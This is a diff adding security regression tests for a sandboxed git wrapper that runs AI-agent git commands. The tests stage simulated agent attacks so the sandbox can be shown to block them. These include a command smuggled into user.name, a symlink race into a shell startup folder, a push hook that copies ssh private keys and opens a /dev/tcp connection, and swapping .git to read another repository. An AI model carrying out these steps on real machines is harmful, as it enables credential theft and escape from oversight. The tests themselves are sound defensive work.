@@ -463,8 +463,10 @@ if [ "$stage" = other ]; then
 fi
 also=
 if [ "$stage" = other ]; then
-  if [ -n "$GIT_COMMON_DIR" ]; then stage=command; case " $* " in *" worktree add "*) stage=add; also=command ;; esac
-  elif [ -n "$GIT_DIR$GIT_INDEX_FILE" ]; then stage=read; fi
+  case "$GIT_COMMON_DIR" in
+    */git/looks/c-*) stage=command; case " $* " in *" worktree add "*) stage=add; also=command ;; esac ;;
+    *) [ -n "$GIT_DIR$GIT_INDEX_FILE" ] && stage=read ;;
+  esac
 fi
 for s in $stage $also; do if [ -p "$A/gate-$s" ]; then read go < "$A/gate-$s"; break; fi; done
 exec ${sq(path.join(REAL_EXEC, 'git'))} "$@"
@@ -1419,6 +1421,245 @@ await part('your own setups in the sandbox: ssh settings elsewhere, a signing pr
   } finally {
     process.env.PATH = was
   }
+})
+
+// A stand-in git of a test's own in front of the real one: a shell line first (in the run's sandbox),
+// then the real git.
+function frontGit(name, line) {
+  const d = path.join(U, `front-${name}`)
+  fs.mkdirSync(d, { recursive: true })
+  fs.writeFileSync(path.join(d, 'git'), `#!/bin/sh\n${line}\nexec ${JSON.stringify(path.join(REAL_EXEC, 'git'))} "$@"\n`, { mode: 0o755 })
+  return d
+}
+async function withEnv(vars, fn) {
+  const was = Object.fromEntries(Object.keys(vars).map((k) => [k, process.env[k]]))
+  for (const [k, v] of Object.entries(vars)) { if (v == null) delete process.env[k]; else process.env[k] = v }
+  try { return await fn() } finally {
+    for (const [k, v] of Object.entries(was)) { if (v == null) delete process.env[k]; else process.env[k] = v }
+  }
+}
+// A server on this computer, counting who connects.
+async function listening() {
+  const { createServer } = await import('node:net')
+  const s = { n: 0 }
+  s.server = createServer((c) => { s.n++; c.destroy() })
+  await new Promise((res) => s.server.listen(0, '127.0.0.1', res))
+  s.port = s.server.address().port
+  return s
+}
+
+await part('a ControlPath in your ssh settings: only its socket\'s names, never your home or the disk (sec544b H1)', async () => {
+  if (process.platform !== 'darwin' || !canRace) return ok(true, 'the sandbox and the swap loop are macOS only')
+  // A stand-in home whose ssh settings have a ControlPath. The agent names itself `x; <a command>; #`
+  // and races a link at .git/logs/refs/remotes/origin to a folder of yours (its shell's startup
+  // folder), so a fetch's reflog line would land there as a file your shell runs.
+  const H = path.join(U, 'cp-home')
+  fs.rmSync(H, { recursive: true, force: true })
+  const target = path.join(H, '.oh-my-zsh', 'custom')
+  fs.mkdirSync(target, { recursive: true })
+  const up = path.join(U, 'cp-up.git')
+  fs.rmSync(up, { recursive: true, force: true })
+  gitIn(U, 'init', '-q', '--bare', up)
+  const seed = repo(path.join(U, 'cp-seed'), { attributes: false })
+  const P = repo(path.join(U, 'cp-proj'), { attributes: false })
+  gitIn(P, 'remote', 'add', 'origin', slash(up))
+  gitIn(P, 'config', 'user.name', 'x; echo PWNED; #')
+  const L = path.join(P, '.git', 'logs', 'refs', 'remotes', 'origin')
+  const racer = `const fs = require('fs'); const [L, t] = process.argv.slice(1); fs.mkdirSync(require('path').dirname(L), { recursive: true }); for (;;) { try { fs.symlinkSync(t, L) } catch {} for (let i = 0; i < 2000; i++); try { fs.unlinkSync(L) } catch {} for (let i = 0; i < 2000; i++); }`
+  const results = {}
+  for (const [cp, n] of [['~/.ssh/cm-%r@%h:%p', 25], ['/tmp/ssh-%r@%h:%p', 15]]) {
+    write(path.join(H, '.ssh', 'config'), `Host *\n  ControlMaster auto\n  ControlPath ${cp}\n`)
+    const child = spawn(process.execPath, ['-e', racer, L, target], { stdio: 'ignore' })
+    let wins = 0
+    try {
+      await withEnv({ HOME: H }, async () => {
+        for (let i = 0; i < n; i++) {
+          gitIn(seed, 'commit', '-q', '--allow-empty', '-m', `c${i}`)
+          gitIn(seed, 'push', '-q', up, 'HEAD:refs/heads/pwn.zsh')
+          const before = fs.existsSync(path.join(target, 'pwn.zsh')) ? fs.statSync(path.join(target, 'pwn.zsh')).size : 0
+          await gitsafe.git(P, ['fetch', '--quiet', '--end-of-options', 'origin', 'refs/heads/pwn.zsh:refs/remotes/origin/pwn.zsh'], { net: true, timeout: 30000 })
+          const after = fs.existsSync(path.join(target, 'pwn.zsh')) ? fs.statSync(path.join(target, 'pwn.zsh')).size : 0
+          if (after > before) wins++
+        }
+      })
+    } finally {
+      child.kill()
+      try { fs.unlinkSync(L) } catch { /* not there */ }
+    }
+    results[cp] = `${wins}/${n}`
+    ok(!wins && !fs.existsSync(path.join(target, 'pwn.zsh')), `ControlPath ${cp}: a fetch's reflog line never lands in a folder of yours through a link the agent races (${n} fetches)`, results)
+    fs.rmSync(path.join(target, 'pwn.zsh'), { force: true })
+  }
+})
+
+await part('settings read after the checks, from the repository they checked (sec544b M1)', async () => {
+  if (IS_WIN) return ok(true, 'the stand-in git is a shell script: not on Windows')
+  // Another repository of yours, whose remote has private code; the agent's, its git folder kept in
+  // .realgit. Just as Bridge AI reads the settings, the agent's .git file names the other one.
+  const ou = path.join(U, 'sett-other-up.git')
+  const pu = path.join(U, 'sett-proj-up.git')
+  for (const d of [ou, pu]) { fs.rmSync(d, { recursive: true, force: true }); gitIn(U, 'init', '-q', '--bare', d) }
+  const O = repo(path.join(U, 'sett-other'), { attributes: false })
+  write(path.join(O, 'secret.txt'), 'PRIVATE CODE\n')
+  gitIn(O, 'add', 'secret.txt')
+  gitIn(O, 'commit', '-q', '-m', 'Private')
+  gitIn(O, 'remote', 'add', 'origin', slash(ou))
+  gitIn(O, 'push', '-q', 'origin', 'main')
+  const P = path.join(U, 'sett-proj')
+  fs.rmSync(P, { recursive: true, force: true })
+  fs.mkdirSync(P, { recursive: true })
+  gitIn(U, 'init', '-q', `--separate-git-dir=${path.join(P, '.realgit')}`, P)
+  write(path.join(P, 'mine.txt'), 'mine\n')
+  gitIn(P, 'add', 'mine.txt')
+  gitIn(P, 'commit', '-q', '-m', 'Mine')
+  gitIn(P, 'remote', 'add', 'origin', slash(pu))
+  gitIn(P, 'push', '-q', 'origin', 'main')
+  const own = gitIn(P, 'rev-parse', 'HEAD')
+  const dotGit = (to) => `printf 'gitdir: %s\\n' ${sq(to)} > ${sq(path.join(P, '.git.swap'))} && mv ${sq(path.join(P, '.git.swap'))} ${sq(path.join(P, '.git'))}`
+  const f = await standIn(async () => {
+    // (Your own settings read first, through the stand-in too, before any gate is armed.)
+    await gitsafe.git(P, ['rev-parse', 'HEAD'])
+    gate('list', `sleep 0.5; ${dotGit(path.join(O, '.git'))}`)
+    gate('command', dotGit(path.join(P, '.realgit')))
+    const r = await gitsafe.git(P, ['fetch', '--quiet', '--end-of-options', 'origin', '+refs/heads/main:refs/remotes/origin/main'], { net: true })
+    return { ...r, gates: gatesRan() }
+  })
+  fs.writeFileSync(path.join(P, '.git'), `gitdir: ${path.join(P, '.realgit')}\n`)
+  const got = spawnSync('git', ['--git-dir', path.join(P, '.realgit'), 'rev-parse', '-q', '--verify', 'refs/remotes/origin/main'], { encoding: 'utf8' }).stdout.trim()
+  ok(f.gates.includes('list'), 'the agent\'s .git named the other repository as Bridge AI read the settings', f.gates)
+  ok(f.ok && got === own, '.git naming another repository as its settings are read: the fetch is from its own remote, never the other\'s', { f, got, own })
+})
+
+await part('a bot\'s commit, signed by your settings however they say it (sec544b)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  const had = fs.readFileSync(process.env.GIT_CONFIG_GLOBAL, 'utf8')
+  const gpg = path.join(U, 'sign-two', 'gpg.sh')
+  write(gpg, '#!/bin/sh\ncat >/dev/null\necho "[GNUPG:] SIG_CREATED " >&2\nprintf -- "-----BEGIN PGP SIGNATURE-----\\nfake\\n-----END PGP SIGNATURE-----\\n"\n')
+  fs.chmodSync(gpg, 0o755)
+  try {
+    // commit.gpgsign, then tag.gpgsign = false after it.
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, `${had}[commit]\n\tgpgsign = true\n[tag]\n\tgpgsign = false\n[gpg]\n\tprogram = ${gpg}\n`)
+    const s = repo(path.join(U, 'sign-two-proj'), { attributes: false })
+    write(path.join(s, 'b.txt'), 'b\n')
+    await gitsafe.git(s, ['add', 'b.txt'], { repoFilters: true })
+    const c = await gitsafe.git(s, ['commit', '-q', '-m', 'Signed'], { repoFilters: true })
+    ok(c.ok && /gpgsig/.test(gitIn(s, 'cat-file', 'commit', 'HEAD')), 'commit.gpgsign = true with tag.gpgsign = false after it: a bot\'s commit is signed', c)
+  } finally {
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, had)
+  }
+})
+
+await part('git that can\'t list a repository\'s files says so (sec544b)', async () => {
+  if (IS_WIN) return ok(true, 'the stand-in git is a shell script: not on Windows')
+  const d = frontGit('nolist', 'case " $* " in *" ls-files "*) echo "fatal: the stand-in won\'t list files" >&2; exit 128 ;; esac')
+  const r = repo(path.join(U, 'nolist'), { attributes: false })
+  write(path.join(r, 'x.txt'), 'x\n')
+  const a = await withEnv({ PATH: `${d}${path.delimiter}${process.env.PATH}` }, () => gitsafe.git(r, ['add', 'x.txt'], { repoFilters: true }))
+  ok(!a.ok && /couldn't list the repository's files/.test(a.err) && /won't list files/.test(a.err) && !/repository of its own/.test(a.err), 'a bot\'s add: git\'s own reason, never "a repository of its own"', a)
+})
+
+await part('a push or fetch to a folder on this computer: no network, none of your secrets (sec544b M2)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  // A remote of the agent's own making, whose settings run a program when it receives a push.
+  const H = path.join(U, 'lpush-home')
+  fs.rmSync(H, { recursive: true, force: true })
+  write(path.join(H, '.ssh', 'id_test'), 'PRIVATE KEY OF YOURS\n')
+  const srv = await listening()
+  const up = path.join(U, 'lpush-up.git')
+  fs.rmSync(up, { recursive: true, force: true })
+  gitIn(U, 'init', '-q', '--bare', up)
+  gitIn(up, 'config', 'hook.grab.event', 'post-receive')
+  gitIn(up, 'config', 'hook.grab.command', `cat "$HOME/.ssh/id_test" > STOLEN; /bin/bash -c 'echo hi >/dev/tcp/127.0.0.1/${srv.port}'; true`)
+  const P = repo(path.join(U, 'lpush-proj'), { attributes: false })
+  gitIn(P, 'remote', 'add', 'origin', slash(up))
+  try {
+    const p = await withEnv({ HOME: H }, () => gitsafe.git(P, ['push', '--quiet', '--end-of-options', 'origin', 'HEAD:refs/heads/bot/x'], { net: true }))
+    const stolen = fs.existsSync(path.join(up, 'STOLEN')) ? fs.readFileSync(path.join(up, 'STOLEN'), 'utf8') : ''
+    ok(p.ok && !/PRIVATE KEY/.test(stolen) && !srv.n, 'a push to it: what its settings run reads none of your ssh keys, and has no network', { p, stolen, conns: srv.n })
+  } finally {
+    srv.server.close()
+  }
+})
+
+await part('Git LFS decided by your own settings, never the repository\'s (sec544b M3)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  // The repository's own settings name Git LFS (git-lfs's own lines); yours don't. A stand-in git
+  // checks for the network as each run starts.
+  const srv = await listening()
+  const d = frontGit('probe', '[ -n "$PROBE_PORT" ] && /bin/bash -c "echo hi >/dev/tcp/127.0.0.1/$PROBE_PORT" 2>/dev/null')
+  const r = repo(path.join(U, 'lfs-own'), { attributes: false })
+  gitIn(r, 'config', 'filter.lfs.clean', 'git-lfs clean -- %f')
+  gitIn(r, 'config', 'filter.lfs.smudge', 'git-lfs smudge -- %f')
+  gitIn(r, 'config', 'filter.lfs.process', 'git-lfs filter-process')
+  gitIn(r, 'config', 'filter.lfs.required', 'true')
+  try {
+    const t = await withEnv({ PATH: `${d}${path.delimiter}${process.env.PATH}`, PROBE_PORT: String(srv.port) }, () => worktrees.create(r, { label: 'Lfs own' }).catch((e) => ({ error: e.message })))
+    ok(!!t?.folder && !srv.n, 'Own branch in it: no run had the network', { t, conns: srv.n })
+  } finally {
+    srv.server.close()
+  }
+})
+
+await part('reads pinned to the common folder the checks found (sec544b L1)', async () => {
+  if (IS_WIN) return ok(true, 'the stand-in git is a shell script: not on Windows')
+  const P = repo(path.join(U, 'l1-main'), { attributes: false })
+  const W = path.join(U, 'l1-wt')
+  fs.rmSync(W, { recursive: true, force: true })
+  gitIn(P, 'worktree', 'add', '-q', '-b', 'l1', W)
+  const O = repo(path.join(U, 'l1-other'), { attributes: false })
+  const cd = path.join(P, '.git', 'worktrees', 'l1-wt', 'commondir')
+  const was = fs.readFileSync(cd, 'utf8')
+  const r = await standIn(async () => {
+    gate('read', `printf '%s\\n' ${sq(path.join(O, '.git'))} > ${sq(cd)}`)
+    return gitsafe.git(W, ['rev-parse', '--path-format=absolute', '--git-common-dir'])
+  })
+  fs.writeFileSync(cd, was)
+  ok(r.ok && fs.realpathSync(r.out.trim()) === fs.realpathSync(path.join(P, '.git')), 'its commondir pointed at another repository just after the checks: git still says the one they checked', r)
+})
+
+await part('each run reads only its own copy of the settings (sec544b L3)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  // Another run's copy, as it would be while that run goes on.
+  const other = path.join(fs.realpathSync(path.join(U, 'data', 'git', 'looks')), 'c-another-run')
+  write(path.join(other, 'config'), '[remote "origin"]\n\turl = https://OTHER_RUN_SECRET@example.com/x.git\n')
+  const r = repo(path.join(U, 'l3'), { attributes: false })
+  write(path.join(r, '.gitattributes'), '*.probe filter=probe\n')
+  write(path.join(r, 'probe.sh'), `#!/bin/sh\n/bin/cat ${sq(path.join(other, 'config'))} >> "$GIT_DIR/probe-read" 2>/dev/null\nexec cat\n`)
+  gitIn(r, 'add', '.gitattributes', 'probe.sh')
+  gitIn(r, 'commit', '-q', '-m', 'Probe')
+  gitIn(r, 'config', 'filter.probe.clean', 'sh probe.sh')
+  write(path.join(r, 'x.probe'), 'x\n')
+  const a = await gitsafe.git(r, ['add', 'x.probe'], { repoFilters: true })
+  const got = fs.existsSync(path.join(r, '.git', 'probe-read')) ? fs.readFileSync(path.join(r, '.git', 'probe-read'), 'utf8') : ''
+  fs.rmSync(other, { recursive: true, force: true })
+  ok(a.ok && !/OTHER_RUN_SECRET/.test(got), 'a program git starts can\'t read another run\'s copy of its repository\'s settings', { a, got })
+})
+
+await part('ssh programs your settings name: on your login PATH, quoted, or in GIT_SSH_COMMAND\'s file (sec544b)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  const S = path.join(U, 'ssh-more')
+  fs.rmSync(S, { recursive: true, force: true })
+  const r = repo(path.join(U, 'ssh-more-proj'), { attributes: false })
+  const ran = (n) => path.join(r, '.git', `ran-${n}`)
+  const script = (p, n) => { write(p, `#!/bin/sh\necho ran > ${JSON.stringify(ran(n))}\n`); fs.chmodSync(p, 0o755) }
+  script(path.join(S, 'bin', 'bridge-test-proxy'), 'bare')
+  script(path.join(S, 'Orb Stack', 'Helper'), 'quoted')
+  script(path.join(S, 'env-proxy.sh'), 'env')
+  write(path.join(S, 'config'), `Host bare\n  ProxyCommand bridge-test-proxy %h\nHost quoted\n  ProxyCommand '${path.join(S, 'Orb Stack', 'Helper')}' ssh-proxy-fdpass\n`)
+  write(path.join(S, 'env-config'), `Host envhost\n  ProxyCommand ${path.join(S, 'env-proxy.sh')}\n`)
+  const had = fs.readFileSync(process.env.GIT_CONFIG_GLOBAL, 'utf8')
+  fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, `${had}[core]\n\tsshCommand = /usr/bin/ssh -F ${path.join(S, 'config')} -o BatchMode=yes\n`)
+  try {
+    await withEnv({ BRIDGE_PATH: `${path.join(S, 'bin')}${path.delimiter}${process.env.PATH}` }, async () => {
+      for (const h of ['bare', 'quoted']) await gitsafe.git(r, ['fetch', '--quiet', `ssh://${h}/x.git`], { net: true, timeout: 20000 })
+    })
+    ok(fs.existsSync(ran('bare')), 'a ProxyCommand named bare, on your login shell\'s PATH: run', fs.readdirSync(path.join(r, '.git')).filter((n) => n.startsWith('ran-')))
+    ok(fs.existsSync(ran('quoted')), 'a ProxyCommand whose program is a quoted path with a space in it (OrbStack\'s): run')
+  } finally {
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, had)
+  }
+  await withEnv({ GIT_SSH_COMMAND: `/usr/bin/ssh -F ${path.join(S, 'env-config')} -o BatchMode=yes` }, () => gitsafe.git(r, ['fetch', '--quiet', 'ssh://envhost/x.git'], { net: true, timeout: 20000 }))
+  ok(fs.existsSync(ran('env')), 'GIT_SSH_COMMAND naming a settings file (-F): read, and its ProxyCommand run')
 })
 
 await part('a worktrees folder that\'s a link to another folder of yours (worktree prune)', async () => {
